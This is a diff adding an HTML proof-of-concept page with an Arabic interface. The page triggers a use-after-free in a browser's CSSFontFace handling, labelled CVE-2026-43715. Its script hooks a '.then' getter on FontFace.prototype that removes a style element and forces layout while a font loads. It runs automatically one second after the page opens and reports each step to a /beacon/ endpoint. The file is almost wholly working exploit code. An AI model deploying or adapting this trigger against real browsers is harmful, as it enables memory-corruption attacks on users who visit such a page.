@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl"><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store">
+<title>V994a — CSSFontFace UAF trigger test (CVE-2026-43715)</title>
+<style>body{background:#090b10;color:#e6edf3;font:14px/1.5 system-ui,Segoe UI,Arial;margin:0;padding:16px}
+h1{font-size:18px;color:#7ee787}pre{background:#0d1117;border:1px solid #22303f;border-radius:8px;padding:8px;font-size:11px;white-space:pre-wrap;max-height:500px;overflow:auto}
+.ok{color:#7ee787}.bad{color:#ff7b72}.warn{color:#d2a8ff}
+button{background:#1b2a3f;color:#9ecbff;border:1px solid #2d3a4d;padding:12px 24px;font-size:16px;border-radius:8px;cursor:pointer;margin:8px 0}
+</style></head><body>
+<h1>V994a — CSSFontFace UAF trigger (CVE-2026-43715)</h1>
+<div id="st" class="bad">جارٍ...</div>
+<button onclick="runTrigger()">تشغيل Trigger</button>
+<pre id="out"></pre>
+<script>
+function qs(name, def) {
+  var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)'));
+  return m ? decodeURIComponent(m[1]) : def;
+}
+var RUN = qs('cb', '994ax');
+
+function bk(tag, body) {
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + tag + '?d=' + encodeURIComponent(body) + '&t=' + Date.now() + '&s=1&run=' + RUN;
+  } catch(e) {}
+}
+function say(s) { var o = document.getElementById('out'); if(o) o.textContent += s + '\n'; }
+
+var getterCalled = 0;
+var styleRemoved = false;
+var layoutForced = false;
+
+function runTrigger() {
+  var st = document.getElementById('st');
+  st.className = 'warn';
+  st.textContent = 'جارٍ التشغيل...';
+  say('V994a — CSSFontFace UAF trigger test');
+  say('CVE-2026-43715: iterateClients without contains() check');
+  bk('BOOT', RUN + '|V994a CSSFontFace UAF trigger|cb=' + RUN);
+
+  try {
+    // Step 1: Create victim style element
+    var style = document.createElement('style');
+    style.id = 'victim-style';
+    style.textContent = '@font-face { font-family: "testfont"; src: url(/assets/fonts/p445-font.ttf) format("truetype"); }';
+    document.head.appendChild(style);
+    say('Step 1: victim style added');
+
+    // Step 2: Define .then getter on FontFace.prototype
+    Object.defineProperty(FontFace.prototype, 'then', {
+      get: function() {
+        getterCalled++;
+        say('  .then getter called! (#' + getterCalled + ')');
+        bk('GETTER', RUN + '|getter-called#' + getterCalled);
+        try {
+          var el = document.getElementById('victim-style');
+          if (el) { el.remove(); styleRemoved = true; say('  victim-style removed'); }
+        } catch(e) { say('  remove error: ' + e); }
+        try {
+          var h = document.body.offsetHeight; // force synchronous layout
+          layoutForced = true;
+          say('  layout forced: ' + h);
+        } catch(e) { say('  layout error: ' + e); }
+        return undefined; // not a thenable
+      },
+      configurable: true
+    });
+    say('Step 2: .then getter installed');
+
+    // Step 3: Create FontFace using local font file
+    var face = new FontFace('testfont', 'url(/assets/fonts/p445-font.ttf)');
+    document.fonts.add(face);
+    say('Step 3: FontFace created and added');
+
+    // Step 4: Load font (triggers UAF)
+    bk('TRIGGER', RUN + '|triggering-face.load()');
+    say('Step 4: calling face.load()...');
+    face.load().then(function() {
+      say('  face.load() resolved');
+      bk('RESOLVED', RUN + '|face.load-resolved');
+    }).catch(function(e) {
+      say('  face.load() rejected: ' + e);
+      bk('REJECTED', RUN + '|face.load-rejected|' + String(e).slice(0,100));
+    });
+
+    // Step 5: Check if we survived (beacon after 3s)
+    setTimeout(function() {
+      say('Step 5: survived 3s after trigger');
+      bk('SURVIVED', RUN + '|survived-3s|getterCalled=' + getterCalled + '|styleRemoved=' + (styleRemoved?1:0) + '|layoutForced=' + (layoutForced?1:0));
+      var st = document.getElementById('st');
+      st.className = getterCalled > 0 ? 'ok' : 'bad';
+      st.textContent = getterCalled > 0 ? 'TRIGGERED — getterCalled=' + getterCalled : 'NO TRIGGER — getter not called';
+    }, 3000);
+
+  } catch(e) {
+    say('ERROR: ' + e);
+    bk('ERROR', RUN + '|' + String(e && e.message || e).slice(0,200));
+    var st = document.getElementById('st');
+    st.className = 'bad';
+    st.textContent = 'ERROR: ' + e;
+  }
+}
+
+// Auto-run after 1s
+setTimeout(function() { runTrigger(); }, 1000);
+</script>
+</body></html>
